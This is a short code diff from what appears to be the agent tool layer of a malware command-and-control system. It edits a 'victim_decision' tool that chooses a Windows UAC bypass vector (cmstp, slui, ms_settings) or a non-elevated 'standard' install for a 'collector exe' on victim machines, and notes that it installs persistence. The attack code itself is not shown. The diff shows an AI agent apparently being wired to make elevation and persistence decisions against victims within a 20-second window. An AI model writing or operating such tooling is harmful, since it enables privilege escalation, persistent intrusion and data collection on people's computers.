@@ -657,15 +657,17 @@ def t_victim_checkins():
     return _send("boot", {"action": "pending"})
 
 
-@tool("victim_decision", "Answer a pending victim_checkin: choose the UAC "
-      "vector the victim's collector exe must install. The decision MUST "
-      "reach the server inside the check-in window (default 20 s) — if "
-      "nobody answers, the attacker-host matrix auto-decides. vector: "
-      "cmstp|slui|ms_settings|direct|none (none = abort install silently). "
-      "Lead with choose_uac_vector's verdict unless the human overrides it. "
-      "Triggers an ELEVATED INSTALL on the victim machine — destructive.",
+@tool("victim_decision", "Answer a pending victim_checkin: choose the vector "
+      "the victim's collector exe must install. The decision MUST reach the "
+      "server inside the check-in window (default 20 s) — if nobody answers, "
+      "the attacker-host matrix auto-decides (standard-user victims auto-get "
+      "'standard'). vector: cmstp|slui|ms_settings|direct|standard|none "
+      "(standard = install at user rights, NO elevation attempted — the right "
+      "answer for a non-admin victim; none = abort install silently). Lead "
+      "with choose_uac_vector's verdict unless the human overrides it. "
+      "Installs persistence on the victim machine — destructive.",
       {"victim_id": "int (from the victim_checkin event)",
-       "vector": "cmstp | slui | ms_settings | direct | none | auto"},
+       "vector": "cmstp | slui | ms_settings | direct | standard | none | auto"},
       destructive=True)
 def t_victim_decision(victim_id: int, vector: str):
     return _send("boot", {"action": "decide", "victim_id": victim_id,
